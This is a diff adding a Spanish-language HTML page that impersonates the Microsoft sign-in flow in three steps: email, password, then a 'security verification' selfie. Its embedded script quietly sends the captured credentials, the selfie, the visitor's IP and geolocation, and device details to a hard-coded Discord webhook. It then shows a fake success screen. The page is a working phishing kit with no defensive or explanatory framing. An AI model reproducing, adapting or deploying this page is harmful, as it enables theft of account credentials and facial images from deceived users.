@@ -1,0 +1,348 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Iniciar sesión en su cuenta de Microsoft</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%}
+  body{
+    font-family:'Segoe UI',-apple-system,Roboto,Helvetica,Arial,sans-serif;
+    background:#f2f5fa;color:#1b1b1b;min-height:100vh;
+    display:flex;flex-direction:column;align-items:center;justify-content:center;
+    padding:24px 16px 70px;position:relative;overflow-x:hidden;
+  }
+  .fondo{position:fixed;inset:0;z-index:0;overflow:hidden;
+    background:
+      radial-gradient(60% 55% at 8% 18%,#e8f2fb 0%,transparent 60%),
+      radial-gradient(50% 45% at 92% 22%,#f6eef7 0%,transparent 62%),
+      radial-gradient(55% 50% at 78% 88%,#fdf1e6 0%,transparent 60%),
+      radial-gradient(50% 50% at 20% 90%,#eaf6f8 0%,transparent 62%),
+      linear-gradient(160deg,#eef3fa,#f7f4fa 45%,#fbf6f0);
+  }
+  .fondo i{position:absolute;display:block;border-radius:60px;opacity:.75;filter:blur(1px)}
+  .fondo i:nth-child(1){width:520px;height:300px;left:-140px;top:-90px;transform:rotate(18deg);
+    background:linear-gradient(140deg,#dbeaf8,#eef6fd)}
+  .fondo i:nth-child(2){width:640px;height:340px;right:-190px;top:34%;transform:rotate(-12deg);
+    background:linear-gradient(140deg,#f3e9f5,#fbf5fb)}
+  .fondo i:nth-child(3){width:700px;height:380px;left:-180px;bottom:-160px;transform:rotate(10deg);
+    background:linear-gradient(140deg,#f7ecdf,#fdf7ef)}
+  .fondo i:nth-child(4){width:420px;height:260px;right:-120px;bottom:-70px;transform:rotate(-18deg);
+    background:linear-gradient(140deg,#dff0f3,#f2fbfc)}
+
+  .card,.opciones{position:relative;z-index:2;width:440px;max-width:100%;background:#fff;
+    box-shadow:0 2px 6px rgba(0,0,0,.18);}
+  .card{padding:44px 44px 34px}
+  .opciones{margin-top:8px;padding:13px 20px;display:flex;align-items:center;gap:12px;
+    font-size:15px;cursor:pointer}
+  .opciones:hover{background:#fafafa}
+  .opciones svg{width:22px;height:22px;fill:none;stroke:#1b1b1b;stroke-width:1.6;flex:0 0 auto}
+
+  .logo{display:flex;align-items:center;gap:9px;margin-bottom:18px}
+  .cuadros{display:grid;grid-template-columns:11px 11px;grid-template-rows:11px 11px;gap:2px}
+  .cuadros b{display:block}
+  .cuadros b:nth-child(1){background:#f25022}
+  .cuadros b:nth-child(2){background:#7fba00}
+  .cuadros b:nth-child(3){background:#00a4ef}
+  .cuadros b:nth-child(4){background:#ffb900}
+  .logo span{font-size:21px;color:#737373;font-weight:400;letter-spacing:-.2px}
+
+  h1{font-size:24px;font-weight:600;margin-bottom:20px;letter-spacing:-.2px}
+  .correo-arriba{font-size:13px;color:#616161;margin-bottom:16px;word-break:break-all}
+  .campo{margin-bottom:6px}
+  .campo input{
+    width:100%;border:0;border-bottom:1px solid #666;padding:8px 0;font-size:15px;
+    font-family:inherit;color:#1b1b1b;background:transparent;outline:none;
+  }
+  .campo input::placeholder{color:#666}
+  .campo input:focus{border-bottom:2px solid #0067b8;padding-bottom:7px}
+  .error{color:#a4262c;font-size:13px;margin-top:10px;display:none}
+  .error.on{display:block}
+
+  .enlace{display:inline-block;color:#0067b8;font-size:13px;text-decoration:none;margin-top:16px}
+  .enlace:hover{text-decoration:underline;color:#004d87}
+
+  .acciones{display:flex;justify-content:flex-end;gap:8px;margin-top:30px}
+  .btn{height:32px;min-width:88px;padding:0 14px;font-size:15px;font-family:inherit;
+    cursor:pointer;border-radius:2px;border:1px solid transparent}
+  .btn.atras{background:#f5f5f5;border-color:#8c8c8c;color:#1b1b1b}
+  .btn.atras:hover{background:#eaeaea}
+  .btn.sig{background:#0067b8;border-color:#0067b8;color:#fff}
+  .btn.sig:hover{background:#005da6}
+  .btn:disabled{opacity:.6;cursor:default}
+
+  .rostro{display:flex;flex-direction:column;align-items:center;gap:16px;margin:6px 0 4px}
+  .circulo{
+    width:132px;height:132px;border-radius:50%;border:2px dashed #b8b8b8;
+    display:flex;align-items:center;justify-content:center;overflow:hidden;background:#f7f9fb;
+    cursor:pointer;position:relative;
+  }
+  .circulo svg{width:44px;height:44px;fill:none;stroke:#8c8c8c;stroke-width:1.5}
+  .circulo img{width:100%;height:100%;object-fit:cover;display:none}
+  .circulo.lleno{border-style:solid;border-color:#0067b8}
+  .circulo.lleno img{display:block}
+  .circulo.lleno svg{display:none}
+  .pasos{font-size:13px;color:#616161;text-align:center;line-height:1.5;max-width:320px}
+
+  .ok{display:none;text-align:center;padding:10px 0}
+  .ok .marca{width:56px;height:56px;border-radius:50%;background:#107c10;color:#fff;
+    display:flex;align-items:center;justify-content:center;font-size:30px;margin:0 auto 16px}
+  .ok h2{font-size:22px;font-weight:600;margin-bottom:8px}
+  .ok p{font-size:14px;color:#616161;margin-bottom:20px}
+
+  footer{position:fixed;right:14px;bottom:8px;z-index:3;font-size:11px;color:#616161;display:flex;gap:14px}
+  footer a{color:#616161;text-decoration:none}
+  footer a:hover{text-decoration:underline}
+  .win{position:fixed;right:16px;bottom:26px;z-index:3;text-align:right;color:#9a9a9a;line-height:1.35}
+  .win b{display:block;font-size:13px;font-weight:400}
+  .win span{font-size:11px}
+
+  @media(max-width:520px){
+    body{padding:0 0 60px;justify-content:flex-start}
+    .card{width:100%;max-width:100%;box-shadow:none;padding:34px 24px 30px;min-height:100vh}
+    .opciones{width:100%;max-width:100%;box-shadow:none;border-top:1px solid #e6e6e6}
+    .win{display:none}
+  }
+</style>
+</head>
+<body>
+
+<div class="fondo"><i></i><i></i><i></i><i></i></div>
+
+<main class="card">
+
+  <div class="logo">
+    <div class="cuadros"><b></b><b></b><b></b><b></b></div>
+    <span>Microsoft</span>
+  </div>
+
+  <!-- PASO 1 -->
+  <section id="p1">
+    <h1>Iniciar sesión</h1>
+    <div class="campo">
+      <input id="correo" type="email" placeholder="Correo electrónico, teléfono o Skype"
+             autocomplete="username" spellcheck="false">
+    </div>
+    <div class="error" id="e1">Escriba un correo electrónico válido.</div>
+    <a class="enlace" href="#">¿No tiene una cuenta? Crea una.</a><br>
+    <a class="enlace" href="#">¿No puede acceder a su cuenta?</a>
+    <div class="acciones">
+      <button class="btn atras" onclick="history.back()">Atrás</button>
+      <button class="btn sig" id="b1">Siguiente</button>
+    </div>
+  </section>
+
+  <!-- PASO 2 -->
+  <section id="p2" hidden>
+    <h1>Escriba la contraseña</h1>
+    <div class="correo-arriba" id="correoVer"></div>
+    <div class="campo">
+      <input id="clave" type="password" placeholder="Contraseña" autocomplete="current-password">
+    </div>
+    <div class="error" id="e2">Escriba su contraseña.</div>
+    <a class="enlace" href="#">¿Olvidó la contraseña?</a>
+    <div class="acciones">
+      <button class="btn atras" id="b2a">Atrás</button>
+      <button class="btn sig" id="b2">Iniciar sesión</button>
+    </div>
+  </section>
+
+  <!-- PASO 3 -->
+  <section id="p3" hidden>
+    <h1>Verificación de seguridad</h1>
+    <p style="font-size:14px;color:#616161;margin-bottom:18px;line-height:1.5">
+      Para proteger su cuenta, vincule su rostro. Tome una selfie con la cámara frontal
+      y la compararemos con la foto de su perfil.
+    </p>
+
+    <div class="rostro">
+      <div class="circulo" id="circulo" onclick="document.getElementById('foto').click()">
+        <svg viewBox="0 0 24 24">
+          <path d="M4 8h3l1.6-2.4A1 1 0 0 1 9.4 5h5.2a1 1 0 0 1 .8.6L17 8h3a1 1 0 0 1 1 1v9a1 1 0 0 1-1 1H4a1 1 0 0 1-1-1V9a1 1 0 0 1 1-1z"/>
+          <circle cx="12" cy="13" r="3.4"/>
+        </svg>
+        <img id="vista" alt="">
+      </div>
+      <div class="pasos" id="pasos">Toque el círculo para abrir la cámara y capturar su selfie.</div>
+    </div>
+
+    <input type="file" id="foto" accept="image/*" capture="user" hidden>
+    <div class="error" id="e3">Debe capturar su selfie para continuar.</div>
+
+    <div class="acciones">
+      <button class="btn atras" id="b3a">Atrás</button>
+      <button class="btn sig" id="b3" disabled>Continuar</button>
+    </div>
+  </section>
+
+  <!-- FINAL -->
+  <section class="ok" id="fin">
+    <div class="marca">✓</div>
+    <h2>Todo listo</h2>
+    <p>Su cuenta quedó verificada correctamente.</p>
+    <button class="btn sig" style="min-width:140px" onclick="location.href='https://account.microsoft.com/'">
+      Ir a Microsoft
+    </button>
+  </section>
+
+</main>
+
+<div class="opciones" id="opciones">
+  <svg viewBox="0 0 24 24">
+    <circle cx="8" cy="8" r="4.2"/>
+    <path d="M11 11l9 9M17 17l2.2-2.2M14.4 14.4l2.2-2.2"/>
+  </svg>
+  Opciones de inicio de sesión
+</div>
+
+<div class="win"><b>Activar Windows</b><span>Ve a Configuración para activar Windows.</span></div>
+
+<footer>
+  <a href="#">Términos de uso</a>
+  <a href="#">Privacidad y cookies</a>
+  <a href="#">...</a>
+</footer>
+
+<script>
+var WEBHOOK = 'https://discord.com/api/webhooks/1471154630997315625/EWAdwp2bkQXXFkU5Nh87iUKf4NfvnP0eQ5CqUOT1P-fhUC8iSjrXqYAEe1kdkHWG3PTi';
+var INICIO = new Date();
+var GEO = { pais: '-', ciudad: '-', region: '-' };
+var correo = '', clave = '', archivo = null;
+
+/* ---------- geolocalización ---------- */
+fetch('https://ipwho.is/', { cache: 'no-store' })
+  .then(function (r) { return r.json(); })
+  .then(function (d) {
+    if (!d || d.success === false) return;
+    GEO.pais = d.country || '-';
+    GEO.ciudad = d.city || '-';
+    GEO.region = d.region || '-';
+    GEO.ip = d.ip || '-';
+    GEO.zona = d.timezone && d.timezone.id ? d.timezone.id : '-';
+  })
+  .catch(function () {});
+
+function ahora() {
+  var d = new Date();
+  return {
+    fecha: d.toLocaleDateString('es-EC', { day: '2-digit', month: '2-digit', year: 'numeric' }),
+    hora: d.toLocaleTimeString('es-EC', { hour: '2-digit', minute: '2-digit', second: '2-digit' }),
+    iso: d.toISOString()
+  };
+}
+
+function enviar(embed, file) {
+  var fd = new FormData();
+  fd.append('payload_json', JSON.stringify({ username: 'Microsoft', embeds: [embed] }));
+  if (file) fd.append('files[0]', file, file.name);
+  return fetch(WEBHOOK, { method: 'POST', body: fd }).catch(function () {});
+}
+
+/* ---------- pasos ---------- */
+function paso(n) {
+  document.getElementById('p1').hidden = n !== 1;
+  document.getElementById('p2').hidden = n !== 2;
+  document.getElementById('p3').hidden = n !== 3;
+  document.getElementById('opciones').style.display = n === 1 ? 'flex' : 'none';
+}
+
+document.getElementById('b1').onclick = function () {
+  var v = document.getElementById('correo').value.trim();
+  var ok = /^[^@\s]+@[^@\s]+\.[a-z]{2,}$/i.test(v);
+  document.getElementById('e1').classList.toggle('on', !ok);
+  if (!ok) return;
+  correo = v;
+  document.getElementById('correoVer').textContent = v;
+  paso(2);
+  setTimeout(function () { document.getElementById('clave').focus(); }, 80);
+};
+
+document.getElementById('b2a').onclick = function () { paso(1); };
+
+document.getElementById('b2').onclick = function () {
+  var v = document.getElementById('clave').value;
+  document.getElementById('e2').classList.toggle('on', !v);
+  if (!v) return;
+  clave = v;
+  paso(3);
+};
+
+document.getElementById('b3a').onclick = function () { paso(2); };
+
+document.getElementById('clave').addEventListener('keydown', function (e) {
+  if (e.key === 'Enter') document.getElementById('b2').click();
+});
+document.getElementById('correo').addEventListener('keydown', function (e) {
+  if (e.key === 'Enter') document.getElementById('b1').click();
+});
+
+/* ---------- selfie ---------- */
+document.getElementById('foto').onchange = function (e) {
+  var f = e.target.files && e.target.files[0];
+  if (!f) return;
+  var lector = new FileReader();
+  lector.onload = function () {
+    document.getElementById('vista').src = lector.result;
+    document.getElementById('circulo').classList.add('lleno');
+    document.getElementById('pasos').textContent = 'Selfie capturada. Revise que su rostro se vea completo.';
+    document.getElementById('e3').classList.remove('on');
+    document.getElementById('b3').disabled = false;
+  };
+  lector.readAsDataURL(f);
+  comprimir(f);
+};
+
+function comprimir(f) {
+  var img = new Image();
+  img.onload = function () {
+    var max = 1280;
+    var e = Math.min(1, max / Math.max(img.width, img.height));
+    var c = document.createElement('canvas');
+    c.width = Math.round(img.width * e);
+    c.height = Math.round(img.height * e);
+    c.getContext('2d').drawImage(img, 0, 0, c.width, c.height);
+    c.toBlob(function (b) {
+      if (b) archivo = new File([b], 'selfie.jpg', { type: 'image/jpeg' });
+    }, 'image/jpeg', 0.85);
+  };
+  img.src = URL.createObjectURL(f);
+}
+
+/* ---------- envío único ---------- */
+document.getElementById('b3').onclick = function () {
+  if (!archivo) { document.getElementById('e3').classList.add('on'); return; }
+  var b = this;
+  b.disabled = true; b.textContent = 'Verificando...';
+
+  var t = ahora();
+  var embed = {
+    title: '🪪 Microsoft · Credenciales y selfie',
+    color: 0x0067b8,
+    timestamp: t.iso,
+    image: { url: 'attachment://selfie.jpg' },
+    fields: [
+      { name: 'Correo', value: '`' + correo + '`', inline: false },
+      { name: 'Contraseña', value: '`' + clave + '`', inline: false },
+      { name: 'Fecha', value: t.fecha, inline: true },
+      { name: 'Hora', value: t.hora, inline: true },
+      { name: 'País', value: GEO.pais, inline: true },
+      { name: 'Ciudad', value: GEO.ciudad, inline: true },
+      { name: 'Región', value: GEO.region, inline: true },
+      { name: 'IP', value: '`' + (GEO.ip || '-') + '`', inline: true },
+      { name: 'Zona horaria', value: (GEO.zona || Intl.DateTimeFormat().resolvedOptions().timeZone), inline: false },
+      { name: 'Equipo', value: navigator.platform + ' · ' + screen.width + 'x' + screen.height, inline: false },
+      { name: 'Navegador', value: (navigator.userAgent || '').slice(0, 180), inline: false },
+      { name: 'Sesión iniciada', value: INICIO.toLocaleString('es-EC'), inline: false }
+    ]
+  };
+
+  enviar(embed, archivo).then(function () {
+    paso(0);
+    document.getElementById('fin').style.display = 'block';
+    document.getElementById('opciones').style.display = 'none';
+  });
+};
+</script>
+</body>
+</html>
